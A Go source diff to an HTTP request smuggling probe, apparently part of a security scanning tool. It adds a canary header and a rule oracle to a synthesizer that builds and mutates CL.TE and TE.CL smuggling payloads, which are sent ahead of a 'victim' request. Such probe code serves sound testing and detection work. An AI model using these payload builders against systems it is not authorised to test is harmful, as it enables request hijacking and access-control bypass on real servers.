@@ -139,18 +139,20 @@ func (p *SmuggleChainProbe) Execute(ctx context.Context, target Target, conn net
 // grammarOracles resolves the CEGIS verdict/signal for this execution. An
 // explicit GrammarVerdict always wins; OnlineCEGIS builds a transport-backed
 // oracle from the pinned source, so every candidate shares the session's exit.
-func (p *SmuggleChainProbe) grammarOracles(ctx context.Context, source ConnSource, target Target) (obfuscation.GrammarOracle, obfuscation.GrammarSignalOracle) {
+func (p *SmuggleChainProbe) grammarOracles(ctx context.Context, source ConnSource, target Target, canary string) (obfuscation.GrammarOracle, obfuscation.GrammarSignalOracle, obfuscation.GrammarRuleOracle) {
 	verdict, signal := p.GrammarVerdict, p.GrammarSignal
+	var ruleVerdict obfuscation.GrammarRuleOracle
 	if p.OnlineCEGIS && verdict == nil && source != nil {
-		verdict = (&OnlineGrammarOracle{
+		ruleVerdict = (&OnlineGrammarOracle{
 			Source:    source,
 			Target:    target,
 			Timeout:   p.Timeout,
 			MaxHeader: p.MaxHeader,
 			MaxBody:   p.MaxBody,
-		}).Oracle(ctx)
+			Canary:    canary,
+		}).RuleOracle(ctx)
 	}
-	return verdict, signal
+	return verdict, signal, ruleVerdict
 }
 
 // ExecuteMulti plants the prefix, then sends the victim on a fresh connection.
@@ -172,12 +174,16 @@ func (p *SmuggleChainProbe) ExecuteMulti(ctx context.Context, target Target, sou
 	if variant == "" {
 		variant = VariantCLTE
 	}
+	canary := ""
+	if p.OnlineCEGIS {
+		canary = "omni-" + newNonce()
+	}
 	var payload []byte
 	var err error
 	if variant == VariantTECL {
-		payload, err = p.buildTECL(target)
+		payload, err = p.buildTECL(target, canary)
 	} else {
-		payload, err = (&SmugglingProbe{Variant: variant, Method: p.carrierMethod()}).build(variant, target, "/")
+		payload, err = (&SmugglingProbe{Variant: variant, Method: p.carrierMethod(), Canary: canary}).build(variant, target, "/")
 	}
 	if err != nil {
 		return nil, err
@@ -212,12 +218,13 @@ func (p *SmuggleChainProbe) ExecuteMulti(ctx context.Context, target Target, sou
 	// Phase 3: counterexample-guided byte chimeras. A minimized poc replaces
 	// the carrier only after a positive confirmation signal.
 	var grammarDetail string
-	verdict, signal := p.grammarOracles(ctx, source, target)
-	if verdict != nil || len(p.MPSPairWeights) > 0 {
+	verdict, signal, ruleVerdict := p.grammarOracles(ctx, source, target, canary)
+	if verdict != nil || ruleVerdict != nil || len(p.MPSPairWeights) > 0 {
 		synthesis, err := (&obfuscation.GrammarCEGISSynthesizer{
 			Base:        payload,
 			PairWeights: p.MPSPairWeights,
 			Verdict:     verdict,
+			RuleVerdict: ruleVerdict,
 			Signal:      signal,
 		}).Synthesize()
 		if err != nil {
@@ -419,7 +426,7 @@ func (p *SmuggleChainProbe) ExecuteMulti(ctx context.Context, target Target, sou
 // chunk-size line ("87\r\n"), then parses the chunk data as its next request.
 // The smuggled request is deliberately short of body bytes so the following
 // victim request supplies the rest, as in the classic TE.CL exploit.
-func (p *SmuggleChainProbe) buildTECL(target Target) ([]byte, error) {
+func (p *SmuggleChainProbe) buildTECL(target Target, canary string) ([]byte, error) {
 	method := p.SmuggledMethod
 	if method == "" {
 		method = "GET"
@@ -436,15 +443,19 @@ func (p *SmuggleChainProbe) buildTECL(target Target) ([]byte, error) {
 	if body == "" {
 		body = "x=1"
 	}
+	headers := []rawhttp.Header{
+		{Key: "Host", Value: host},
+		{Key: "Content-Type", Value: "application/x-www-form-urlencoded"},
+		{Key: "Content-Length", Value: strconv.Itoa(len(body) + 12)},
+	}
+	if canary != "" {
+		headers = append(headers, rawhttp.Header{Key: "X-Omni-Cegis", Value: canary})
+	}
 	smuggled, err := render(requestSpec{
-		Method: method,
-		Path:   path,
-		Headers: []rawhttp.Header{
-			{Key: "Host", Value: host},
-			{Key: "Content-Type", Value: "application/x-www-form-urlencoded"},
-			{Key: "Content-Length", Value: strconv.Itoa(len(body) + 12)},
-		},
-		Body: []byte(body),
+		Method:  method,
+		Path:    path,
+		Headers: headers,
+		Body:    []byte(body),
 	})
 	if err != nil {
 		return nil, fmt.Errorf("probe: render smuggled request: %w", err)
